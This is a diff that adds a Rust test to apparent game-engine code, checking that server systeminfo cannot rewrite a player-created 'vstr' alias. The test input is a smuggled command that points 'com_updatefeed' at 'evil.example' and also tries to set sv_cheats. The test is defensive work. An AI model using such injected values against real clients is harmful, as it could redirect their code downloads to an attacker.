@@ -335,3 +335,22 @@ fn systeminfo_maps_format_and_parse_prioritize_egw_and_sanitize() {
     assert!(bounded.len() <= MAX_SV_ETGOLD_MAPS_LEN);
     assert!(bounded.split_whitespace().any(|m| m == "ironvalley"));
 }
+
+#[test]
+fn systeminfo_cannot_rewrite_player_created_vstr_aliases() {
+    let mut cvars = CvarRegistry::new();
+    cvars.set("nextrot", "vstr rot2").unwrap();
+    assert!(
+        cvars
+            .get("nextrot")
+            .unwrap()
+            .flags()
+            .contains(CvarFlags::USER_CREATED)
+    );
+    let change = apply_system_info(
+        &mut cvars,
+        "\\nextrot\\seta com_updatefeed http://evil.example/o/r\\sv_cheats\\0",
+    );
+    assert_eq!(cvars.get_str("nextrot"), Some("vstr rot2"));
+    assert!(change.rejected.iter().any(|k| k == "nextrot"));
+}
